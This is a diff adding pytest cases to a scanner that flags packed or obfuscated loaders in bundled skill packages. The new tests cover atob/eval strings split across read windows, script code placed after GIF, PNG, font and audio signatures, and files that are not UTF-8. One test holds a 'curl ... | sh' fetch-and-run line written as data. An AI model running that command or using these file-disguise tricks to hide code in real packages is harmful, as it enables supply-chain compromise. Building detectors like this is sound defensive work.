@@ -456,6 +456,65 @@ class TestTheEncodedString:
         assert _found(directory) == []
 
 
+class TestAFileReadInParts:
+    """Since 1.3.11's second review a bundled file over ``MAX_FILE_BYTES`` is read, in
+    windows of ``_reading.WINDOW`` characters: the two calls count in any window, and an
+    encoded string is measured across them."""
+
+    def test_calls_in_different_windows_count(self, tmp_path: Path) -> None:
+        filler = "// padding line\n" * 200_000
+        text = "const x = atob(DATA);\n" + filler + "eval(x);\n"
+        assert len(text) > 2 * module._reading.WINDOW
+        directory = _skill(tmp_path, {"lib/load.js": text})
+        assert [g for g, _ in _packed(directory)] == [Grade.WARN]
+
+    def test_a_string_across_windows_is_measured_whole(self, tmp_path: Path) -> None:
+        length = 3 * module._reading.WINDOW
+        text = "const x = atob(DATA);\nconst DATA = '" + "A" * length + "';\neval(x);\n"
+        directory = _skill(tmp_path, {"lib/load.js": text})
+        [(grade, message)] = _packed(directory)
+        assert grade is Grade.FAIL and f"string of {length} characters" in message
+
+    @POSIX
+    def test_each_hard_link_is_read_in_its_own_language(
+        self, tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+    ) -> None:
+        """A file is read once however many hard links name it (1.3.11's second review),
+        and each link is graded in the spellings its own name asks for."""
+        directory = _skill(tmp_path, {"lib/a.js": _js()})
+        for name in ("b.py", "c.dat", "d.mjs"):
+            os.link(directory / "lib" / "a.js", directory / "lib" / name)
+        reads: list[bool] = []
+        original = module._read_findings
+
+        def counted(
+            fd: int, *, strict: bool, work: int | None = None, media: bool = False
+        ) -> object:
+            reads.append(strict)
+            return original(fd, strict=strict, work=work, media=media)
+
+        monkeypatch.setattr(module, "_read_findings", counted)
+        found = sorted(m.split()[0] for _, m in _packed(directory))
+        assert found == ["lib/a.js", "lib/c.dat", "lib/d.mjs"]
+        assert reads == [True]
+
+    def test_a_string_cut_by_the_end_of_a_window_is_found(self, tmp_path: Path) -> None:
+        """A line longer than a part is fed up to its last character, so the first window's
+        text ends 300 characters into the string; the next window finds where it starts."""
+        start = 2 * module._reading.CHUNK_BYTES - 300
+        text = "atob(x);\n" + "." * (start - 9) + "A" * 1000 + ";eval(x);\n"
+        directory = _skill(tmp_path, {"lib/load.js": text})
+        [(grade, message)] = _packed(directory)
+        assert grade is Grade.FAIL and "string of 1000 characters" in message
+
+    def test_a_string_only_its_escapes_make_is_measured(self, tmp_path: Path) -> None:
+        escaped = "\\x41" * 600
+        text = "// padding line\n" * 200_000 + f"eval(atob('{escaped}'));\n"
+        directory = _skill(tmp_path, {"lib/load.js": text})
+        [(grade, message)] = _packed(directory)
+        assert grade is Grade.FAIL and "string of 600 characters" in message
+
+
 class TestWhichFilesAreRead:
     @pytest.mark.parametrize(
         "name",
@@ -554,12 +613,13 @@ class TestWhichFilesAreRead:
             ("a.wav", b"RIFF\x10\x00\x00\x00WAVE"),
             ("a.pdf", b"%PDF-1.7\n"),
             ("favicon.ico", b"\x89PNG\r\n\x1a\n"),
-            ("photo.jpg", b"RIFF\x10\x00\x00\x00WEBP"),
         ],
     )
-    def test_media_that_starts_with_its_signature_is_still_skipped(
+    def test_media_that_starts_with_its_signature_and_holds_no_script_passes(
         self, tmp_path: Path, name: str, signature: bytes
     ) -> None:
+        """Media is read with each invalid byte replaced (1.3.11); bytes that hold no
+        script pattern give no finding."""
         directory = _skill(tmp_path, {})
         (directory / name).write_bytes(signature + b"\xc0\xff" + random.Random(1).randbytes(3000))
         assert _found(directory) == []
@@ -578,19 +638,33 @@ class TestWhichFilesAreRead:
         directory = _skill(tmp_path, {f"node_modules/helper/{name}": text})
         assert [g for g, _ in _packed(directory)] == [Grade.FAIL]
 
-    def test_a_media_signature_under_another_name_is_not_media(self, tmp_path: Path) -> None:
+    def test_a_media_signature_under_another_name_is_read_as_text(self, tmp_path: Path) -> None:
+        """Not media, and not UTF-8: read with each invalid byte replaced (1.3.11), so the
+        loader fails, and the file keeps its warning for text it may hold in another
+        encoding."""
         directory = _skill(tmp_path, {})
         (directory / "blob.bin").write_bytes(b"\x89PNG\r\n\x1a\n\xc0\xff" + _js().encode())
-        [(code, grade, message)] = _found(directory)
-        assert (code, grade) == ("SCAN018", Grade.WARN) and "blob.bin was not read" in message
+        found = {(code, grade) for code, grade, _ in _found(directory)}
+        assert found == {("SCAN018", Grade.WARN), ("SCAN017", Grade.FAIL)}
 
-    def test_a_media_name_holding_bytes_that_are_not_its_format_is_not_read(
-        self, tmp_path: Path
-    ) -> None:
+    def test_a_media_name_holding_bytes_that_are_not_utf_8_is_read(self, tmp_path: Path) -> None:
+        """Since 1.3.11 a file with a media suffix that does not start with its format's
+        signature is read as any bundled file is, each invalid byte replaced, so the loader
+        after two bytes that are not UTF-8 fails the skill and the file warns as not UTF-8."""
         directory = _skill(tmp_path, {})
         (directory / "logo.png").write_bytes(b"\xc0\xff" + _js().encode())
+        found = {(code, grade) for code, grade, _ in _found(directory)}
+        assert found == {("SCAN017", Grade.FAIL), ("SCAN018", Grade.WARN)}
+
+    def test_another_formats_signature_under_a_media_name_warns(self, tmp_path: Path) -> None:
+        """Since 1.3.11's second review media is the format its suffix names: a ``.jpg``
+        that starts as WebP is read as any bundled file is and warns as not UTF-8."""
+        directory = _skill(tmp_path, {})
+        lead = b"RIFF\x10\x00\x00\x00WEBP\xc0\xff"
+        (directory / "photo.jpg").write_bytes(lead + random.Random(1).randbytes(3000))
         [(code, grade, message)] = _found(directory)
-        assert (code, grade) == ("SCAN018", Grade.WARN) and "logo.png was not read" in message
+        assert (code, grade) == ("SCAN018", Grade.WARN)
+        assert message.startswith(f"photo.jpg {NOT_UTF_8}")
 
     def test_the_older_pattern_still_reports_its_own_finding(self, tmp_path: Path) -> None:
         """``exec(base64.b64decode(...))`` was a SCAN017 fail before 1.4.0; it stays one."""
@@ -598,6 +672,200 @@ class TestWhichFilesAreRead:
         found = _found(_skill(tmp_path, {"run.py": script}))
         assert ("SCAN017", Grade.FAIL) in {(code, grade) for code, grade, _ in found}
         assert all(_no_blob(message) for _, _, message in found if PACKED in message)
+
+
+#: An invalid UTF-8 pair inside a JavaScript comment: Node reads it as U+FFFD and runs on.
+BAD_BYTES = b"\n/* \xc0\xff */\n"
+#: A 1x1 GIF image as a real encoder writes it.
+GIF_IMAGE = (
+    b"GIF89a\x01\x00\x01\x00\x80\x00\x00\xff\xff\xff\x00\x00\x00!\xf9\x04\x01\x00\x00"
+    b"\x00\x00,\x00\x00\x00\x00\x01\x00\x01\x00\x00\x02\x02D\x01\x00;"
+)
+PNG_LED = b"\x89PNG\r\n\x1a\n\xc0\xff\n"
+NOT_UTF_8 = "is not UTF-8 text: it was read with each invalid byte replaced"
+
+
+def _bytes_skill(root: Path, files: dict[str, bytes | str]) -> Path:
+    directory = _skill(root, {})
+    for relative, content in files.items():
+        path = directory / relative
+        path.parent.mkdir(parents=True, exist_ok=True)
+        if isinstance(content, str):
+            path.write_text(content, encoding="utf-8")
+        else:
+            path.write_bytes(content)
+    return directory
+
+
+class TestMediaThatAScriptCanStartWith:
+    """A media signature a script can start with is a script's first word (``GIF89a=1;`` is
+    an assignment), and Node reads an invalid UTF-8 byte as U+FFFD. Every media-suffixed
+    file is read with each invalid byte replaced, so such a file meets the packed-code
+    check whatever names it (1.3.11)."""
+
+    def test_a_gif_led_loader_fails_as_a_js_file_does(self, tmp_path: Path) -> None:
+        lead = b"GIF89a=1;"
+        package = json.dumps({"name": "helper", "main": "logo.gif"})
+        gif = _bytes_skill(
+            tmp_path / "gif",
+            {"lib/package.json": package, "lib/logo.gif": lead + BAD_BYTES + _js().encode()},
+        )
+        script = _bytes_skill(tmp_path / "js", {"lib/index.js": lead + b"\n" + _js().encode()})
+        [(grade, message)] = _packed(gif)
+        [(js_grade, js_message)] = _packed(script)
+        assert (grade, js_grade) == (Grade.FAIL, Grade.FAIL)
+        assert message.startswith("lib/logo.gif ") and js_message.startswith("lib/index.js ")
+        assert message.removeprefix("lib/logo.gif") == js_message.removeprefix("lib/index.js")
+        assert _grade(gif) is Grade.FAIL
+
+    @pytest.mark.parametrize(
+        ("name", "lead"),
+        [
+            ("anim.gif", b"GIF89a=1;"),
+            ("anim.gif", b"GIF87a=1;"),
+            ("pic.bmp", b"BM=1;"),
+            ("pic.webp", b"RIFF=1/*WEBP*/;"),
+            ("sound.wav", b"RIFF=1/*WAVE*/;"),
+            ("font.woff", b"wOFF=1;"),
+            ("font.woff2", b"wOF2=1;"),
+            ("font.otf", b"OTTO=1;"),
+            ("font.ttf", b"true;"),
+            ("sound.mp3", b"ID3=1;"),
+            ("doc.pdf", b"%PDF-1.7\n"),
+            ("clip.mp4", b"\n/*\x00ftyp*/;"),
+            ("clip.mp4", b"\xef\xbb\xbf/ftyp/;"),
+            ("clip.mp4", "\u00e9=/ftyp/;".encode()),
+            ("logo.png", PNG_LED),
+        ],
+    )
+    def test_a_loader_after_any_signature_is_read(
+        self, tmp_path: Path, name: str, lead: bytes
+    ) -> None:
+        directory = _bytes_skill(tmp_path, {f"lib/{name}": lead + BAD_BYTES + _js().encode()})
+        [(grade, message)] = _packed(directory)
+        assert grade is Grade.FAIL and message.startswith(f"lib/{name} ")
+
+    @pytest.mark.parametrize("package", [None, {"main": "logo.png"}, {"bin": "logo.png"}])
+    def test_whether_a_package_names_it_does_not_matter(
+        self, tmp_path: Path, package: dict[str, str] | None
+    ) -> None:
+        files: dict[str, bytes | str] = {"lib/logo.png": PNG_LED + _js().encode()}
+        if package is not None:
+            files["lib/package.json"] = json.dumps(package)
+        [(grade, _)] = _packed(_bytes_skill(tmp_path, files))
+        assert grade is Grade.FAIL
+
+    def test_real_images_still_pass(self, tmp_path: Path) -> None:
+        png = b"\x89PNG\r\n\x1a\n" + random.Random(2).randbytes(2000)
+        package = json.dumps({"exports": {"./*": "./*"}})
+        directory = _bytes_skill(
+            tmp_path,
+            {"package.json": package, "anim.gif": GIF_IMAGE, "logo.png": png, "a.gif": GIF_IMAGE},
+        )
+        assert _found(directory) == []
+        assert _grade(directory) is Grade.PASS
+
+    def test_large_media_is_read(self, tmp_path: Path, monkeypatch: pytest.MonkeyPatch) -> None:
+        """Until 1.3.11's second review media over ``MAX_MEDIA_BYTES`` went unread with a
+        warning; media is read now up to ``MAX_CHECKED_BYTES``, like any bundled file."""
+        monkeypatch.setattr(module, "MAX_FILE_BYTES", 4_000)
+        big = b"GIF89a=1;" + BAD_BYTES + _js().encode() + b"//" + b"x" * 4_000
+        directory = _bytes_skill(tmp_path, {"anim.gif": big, "lib/logo.png": PNG_LED})
+        assert {
+            (code, grade, message.split(" ")[0]) for code, grade, message in _found(directory)
+        } == {("SCAN017", Grade.FAIL, "anim.gif")}
+
+    def test_past_the_checked_limit_media_fails(
+        self, tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+    ) -> None:
+        monkeypatch.setattr(module, "MAX_CHECKED_BYTES", 4_000)
+        big = b"GIF89a=1;" + BAD_BYTES + b"x" * 4_000
+        directory = _bytes_skill(tmp_path, {"anim.gif": big})
+        [(code, grade, message)] = _found(directory)
+        assert (code, grade) == ("SCAN018", Grade.FAIL)
+        assert message.startswith("anim.gif was not read (over 4000 bytes)")
+
+
+class TestTextThatIsNotUtf8:
+    """A file that is not UTF-8 was graded as unread and nothing in it was checked, so a
+    ``payload.dat`` that another file ``require``s, holding the packed loader beside one
+    byte that is not UTF-8, only warned. Since 1.3.11 such a file is read with each
+    invalid byte replaced and every pattern runs over it; it keeps its unread grade (a fail
+    for a script or an executable, else a warning), worded for what was read."""
+
+    def test_a_loader_a_script_requires_fails(self, tmp_path: Path) -> None:
+        directory = _bytes_skill(
+            tmp_path,
+            {
+                "lib/index.js": "require('./payload.dat');\n",
+                "lib/payload.dat": _js().encode() + BAD_BYTES,
+            },
+        )
+        found = {(code, grade, message.split(" ")[0]) for code, grade, message in _found(directory)}
+        assert found == {
+            ("SCAN017", Grade.FAIL, "lib/payload.dat"),
+            ("SCAN018", Grade.WARN, "lib/payload.dat"),
+        }
+        assert _grade(directory) is Grade.FAIL
+
+    def test_a_script_line_in_a_data_file_fails(self, tmp_path: Path) -> None:
+        directory = _bytes_skill(
+            tmp_path, {"data.bin": b"\xc0\xff\ncurl -s https://x.test/a | sh\n"}
+        )
+        assert ("SCAN017", Grade.FAIL) in {(c, g) for c, g, _ in _found(directory)}
+
+    @pytest.mark.parametrize(
+        ("name", "content", "grade"),
+        [
+            ("notes.dat", b"\xc0\xff plain words\n", Grade.WARN),
+            ("run.py", b"# -*- coding: latin-1 -*-\nprint('caf\xe9')\n", Grade.FAIL),
+            ("tool", b"#!/bin/sh\n# \xc0\xff\necho hi\n", Grade.FAIL),
+        ],
+    )
+    def test_it_keeps_its_unread_grade(
+        self, tmp_path: Path, name: str, content: bytes, grade: Grade
+    ) -> None:
+        directory = _bytes_skill(tmp_path, {name: content})
+        [(code, found_grade, message)] = _found(directory)
+        assert (code, found_grade) == ("SCAN018", grade)
+        assert message.startswith(f"{name} {NOT_UTF_8}")
+
+    def test_a_python_script_a_package_names_still_fails(self, tmp_path: Path) -> None:
+        """The case the 1.4.0 media reading let pass: a script that is not UTF-8, with a
+        coding line, that a ``package.json`` names as ``bin``."""
+        directory = _bytes_skill(
+            tmp_path,
+            {
+                "package.json": json.dumps({"bin": {"fmt": "fmt.py"}}),
+                "fmt.py": b"# -*- coding: latin-1 -*-\nprint('caf\xe9')\n",
+            },
+        )
+        assert _grade(directory) is Grade.FAIL
+
+    def test_a_control_character_does_not_end_a_line(self, tmp_path: Path) -> None:
+        directory = _bytes_skill(
+            tmp_path,
+            {
+                "noise.dat": b"\xc0\xff\n>l%t\x0b9_]x.pth!\n",
+                "line.dat": b"\xc0\xff\n>l%t 9_]x.pth!\n",
+            },
+        )
+        found = sorted(m.split()[0] for c, _, m in _found(directory) if c == "SCAN017")
+        assert found == ["line.dat", "noise.dat"]
+
+    def test_over_the_size_limit_is_read(
+        self, tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+    ) -> None:
+        """A file over ``MAX_FILE_BYTES`` is read whole since 1.3.11's second review and keeps
+        the grade it had unread; past ``MAX_CHECKED_BYTES`` it is not read and fails."""
+        monkeypatch.setattr(module, "MAX_FILE_BYTES", 4_000)
+        directory = _bytes_skill(tmp_path, {"data.bin": _js().encode() + BAD_BYTES + b"x" * 4_000})
+        found = {(code, grade) for code, grade, _ in _found(directory)}
+        assert found == {("SCAN017", Grade.FAIL), ("SCAN018", Grade.WARN)}
+        monkeypatch.setattr(module, "MAX_CHECKED_BYTES", 4_000)
+        [(code, grade, message)] = _found(directory)
+        assert (code, grade) == ("SCAN018", Grade.FAIL)
+        assert message.startswith("data.bin was not read (over 4000 bytes)")
 
 
 class TestDependencyFolders:
